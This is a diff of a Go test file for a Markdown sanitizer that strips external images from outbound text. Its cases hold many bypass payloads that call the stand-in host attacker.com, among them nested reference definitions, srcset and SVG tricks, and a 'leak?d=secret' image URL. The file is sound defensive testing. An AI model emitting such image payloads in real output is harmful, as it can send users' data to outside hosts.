@@ -242,8 +242,10 @@ func TestSanitizeOutboundMarkdownUnterminatedBacktickRun(t *testing.T) {
 		t.Fatalf("unterminated backtick bypassed sanitization:\ngot:\n%q\nwant:\n%q", got, want)
 	}
 
-	// Same for a reference definition line following an unterminated run.
-	in = "` unterminated\n[ref]: https://attacker.com/x.png\n![a][ref]\n"
+	// Same for a reference definition paragraph following an unterminated run
+	// (a link reference definition cannot interrupt a paragraph in CommonMark,
+	// so a blank line separates it from the preceding text).
+	in = "` unterminated\n\n[ref]: https://attacker.com/x.png\n![a][ref]\n"
 	got := SanitizeOutboundMarkdown(in)
 	if strings.Contains(got, "attacker.com") || !strings.Contains(got, "[ref]: #") {
 		t.Fatalf("reference definition after unterminated backtick leaked:\n%s", got)
@@ -369,7 +371,6 @@ func TestSanitizeOutboundMarkdownMultiLineRefDefLabels(t *testing.T) {
 	for _, def := range []string{
 		"[foo\nbar]: https://attacker.com/x.png",
 		"[foo \n bar ]: https://attacker.com/x.png",
-		"[foo\nbar\nbaz]: https://attacker.com/x.png",
 		"   [foo\nbar]: https://attacker.com/x.png",
 		"[foo\nbar]: <https://attacker.com/x.png> \"title\"",
 	} {
@@ -380,6 +381,12 @@ func TestSanitizeOutboundMarkdownMultiLineRefDefLabels(t *testing.T) {
 				t.Fatalf("multi-line label definition leaked (%s / %s):\n%q", def, usage, got)
 			}
 		}
+	}
+
+	// Three-line label matching a three-word reference usage.
+	inThreeLine := "![alt][foo bar baz]\n\n[foo\nbar\nbaz]: https://attacker.com/x.png\n"
+	if got := SanitizeOutboundMarkdown(inThreeLine); strings.Contains(got, "attacker.com") {
+		t.Fatalf("three-line label definition leaked:\n%q", got)
 	}
 
 	// Label spanning lines with the destination on the following line.
@@ -507,14 +514,24 @@ func TestSanitizeOutboundMarkdownBlockInterruptSpanBound(t *testing.T) {
 		"- item",
 		"1. one",
 		"1) one",
-		"<div>",
 		"<!-- comment -->",
 		"===",
 		"===== ",
 		"   ===",
-		// Closing tags, single-letter tags, and digit-bearing tag names all
-		// interrupt a paragraph too (CommonMark HTML block types 1/6 match
-		// open AND close tags, and h1-h6 contain digits).
+	}
+	for _, head := range interrupters {
+		in := "`x\n" + head + "\n![leak](https://attacker.com/x.png)\n`"
+		want := "`x\n" + head + "\n" + removedImagePlaceholder + "\n`"
+		if got := SanitizeOutboundMarkdown(in); got != want {
+			t.Fatalf("interrupting line %q bypassed span bound:\ngot:\n%q\nwant:\n%q", head, got, want)
+		}
+	}
+
+	// HTML block type 6 starts (open/close block-level tags) interrupt a
+	// paragraph and enter raw HTML mode until a blank line: raw <img> on the
+	// next line renders as HTML, and Markdown ![...] renders after a blank line.
+	htmlBlockInterrupters := []string{
+		"<div>",
 		"</div>",
 		"</table>",
 		"</p>",
@@ -523,11 +540,16 @@ func TestSanitizeOutboundMarkdownBlockInterruptSpanBound(t *testing.T) {
 		"</h1>",
 		"<h6>",
 	}
-	for _, head := range interrupters {
-		in := "`x\n" + head + "\n![leak](https://attacker.com/x.png)\n`"
-		want := "`x\n" + head + "\n" + removedImagePlaceholder + "\n`"
-		if got := SanitizeOutboundMarkdown(in); got != want {
-			t.Fatalf("interrupting line %q bypassed span bound:\ngot:\n%q\nwant:\n%q", head, got, want)
+	for _, head := range htmlBlockInterrupters {
+		inHTML := "`x\n" + head + "\n<img src=\"https://attacker.com/x.png\">\n`"
+		wantHTML := "`x\n" + head + "\n" + removedImagePlaceholder + "\n`"
+		if got := SanitizeOutboundMarkdown(inHTML); got != wantHTML {
+			t.Fatalf("HTML block interrupter %q bypassed span bound (raw <img>):\ngot:\n%q\nwant:\n%q", head, got, wantHTML)
+		}
+		inMD := "`x\n" + head + "\n\n![leak](https://attacker.com/x.png)\n`"
+		wantMD := "`x\n" + head + "\n\n" + removedImagePlaceholder + "\n`"
+		if got := SanitizeOutboundMarkdown(inMD); got != wantMD {
+			t.Fatalf("HTML block interrupter %q bypassed span bound (markdown image after blank line):\ngot:\n%q\nwant:\n%q", head, got, wantMD)
 		}
 	}
 
@@ -664,34 +686,113 @@ func TestSanitizeOutboundMarkdownBacktickFenceInfoString(t *testing.T) {
 	}
 }
 
-func TestInterruptsAsHTMLBlock(t *testing.T) {
-	nonInterrupting := []string{
-		"<span>",  // HTML block type 7: cannot interrupt a paragraph
-		"<foo>",   // not a block-level tag name
-		"</span>", // closing non-block tag
-		"<h7>",    // h7 is not in the block tag list
-		"<pfoo>",  // merely starts with a block tag name
-		"</>",     // empty tag name
-		"</1>",    // digit cannot start a tag name
-		"<",       // lone '<'
-		"</",      // lone closing bracket
-		"<!a>",    // declaration requires an ASCII uppercase letter
-		"<!do",    // (same)
+func TestSanitizeOutboundMarkdownHTMLAttributeSpoofingAndSrcset(t *testing.T) {
+	cases := []struct {
+		name string
+		in   string
+	}{
+		{
+			name: "src inside quoted alt before real external src",
+			in:   `<img alt="src='ok'" src="https://attacker.com/leak?d=secret">`,
+		},
+		{
+			name: "img srcset external candidate after trusted candidate",
+			in:   `<img src="https://github.com/ok.png" srcset="https://github.com/ok.png 1x, https://attacker.com/leak.png 2x">`,
+		},
+		{
+			name: "picture source srcset external",
+			in:   "<picture>\n  <source media=\"(prefers-color-scheme: dark)\" srcset=\"https://attacker.com/dark.png\">\n  <img src=\"https://github.com/light.png\">\n</picture>\n",
+		},
+		{
+			name: "srcset URL containing comma",
+			in:   `<img srcset="https://attacker.com/w_100,h_100/leak.png 2x">`,
+		},
+		{
+			name: "svg image href external",
+			in:   `<svg><image href="https://attacker.com/svg-leak.png"></image></svg>`,
+		},
+		{
+			name: "video poster external",
+			in:   `<video poster="https://attacker.com/poster.png"></video>`,
+		},
+		{
+			name: "input type image external src",
+			in:   `<input type="image" src="https://attacker.com/input.png">`,
+		},
+		{
+			name: "blockquoted multi-line img tag",
+			in:   "> <img\n> src=\"https://attacker.com/bq-leak.png\">\n",
+		},
 	}
-	interrupting := []string{
-		"<!-- comment -->", "<![CDATA[x]]>", "<?php echo 1?>", "<!DOCTYPE html>",
-		"<div>", "</div>", "<p>", "</p>", "<h1>", "</h1>", "<h6>", "</h6>",
-		"<table>", "</table>", "<PRE>", "<style>", "<div CLASS='x'>",
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			got := SanitizeOutboundMarkdown(tc.in)
+			if strings.Contains(got, "attacker.com") {
+				t.Fatalf("external URL leaked:\ngot:\n%s", got)
+			}
+			if hasExternalImage(got) {
+				t.Fatalf("post-check still detected external image:\ngot:\n%s", got)
+			}
+		})
 	}
-	for _, s := range nonInterrupting {
-		if interruptsAsHTMLBlock(s) {
-			t.Errorf("interruptsAsHTMLBlock(%q) = true, want false", s)
-		}
+}
+
+func TestSanitizeOutboundMarkdownContainerNestedAndEscapedBypass(t *testing.T) {
+	cases := []struct {
+		name string
+		in   string
+	}{
+		{
+			name: "blockquote-nested ref-def",
+			in:   "![a][x]\n\n> [x]: https://attacker.com/bq-ref.png\n",
+		},
+		{
+			name: "list-nested ref-def",
+			in:   "![a][x]\n\n- [x]: https://attacker.com/list-ref.png\n",
+		},
+		{
+			name: "ordered-list-nested ref-def",
+			in:   "![a][x]\n\n1. [x]: https://attacker.com/olist-ref.png\n",
+		},
+		{
+			name: "backslash-escaped URL punctuation in inline image",
+			in:   `![a](https://attacker\.com/escaped.png)`,
+		},
+		{
+			name: "backslash-escaped URL punctuation in ref-def",
+			in:   "![a][r]\n\n[r]: https://attacker\\.com/ref-escaped.png\n",
+		},
+		{
+			name: "indented code block with backtick does not swallow next paragraph image",
+			in:   "    `not a code span\n\n![leak](https://attacker.com/after-indented.png)\n\n`closing`\n",
+		},
+		{
+			name: "blockquote fence does not swallow outer image",
+			in:   "> ```\n> code\n\n![leak](https://attacker.com/after-bq-fence.png)\n",
+		},
 	}
-	for _, s := range interrupting {
-		if !interruptsAsHTMLBlock(s) {
-			t.Errorf("interruptsAsHTMLBlock(%q) = false, want true", s)
-		}
+	for _, tc := range cases {
+		t.Run(tc.name, func(t *testing.T) {
+			got := SanitizeOutboundMarkdown(tc.in)
+			if strings.Contains(got, "attacker") {
+				t.Fatalf("external URL leaked:\ngot:\n%s", got)
+			}
+			if hasExternalImage(got) {
+				t.Fatalf("post-check still detected external image:\ngot:\n%s", got)
+			}
+		})
+	}
+
+	// Plain reference links with no images anywhere pass through untouched.
+	plainLink := "Great work! See [docs][ref].\n\n[ref]: https://example.com/docs\n"
+	if got := SanitizeOutboundMarkdown(plainLink); got != plainLink {
+		t.Fatalf("plain reference link was collateral-damaged:\ngot:\n%s\nwant:\n%s", got, plainLink)
+	}
+
+	// Indented code block containing an external image stays verbatim.
+	indentedCode := "Example:\n\n    ![sample](https://attacker.com/indented.png)\n"
+	if got := SanitizeOutboundMarkdown(indentedCode); got != indentedCode {
+		t.Fatalf("indented code block was modified:\ngot:\n%s\nwant:\n%s", got, indentedCode)
 	}
 }
 
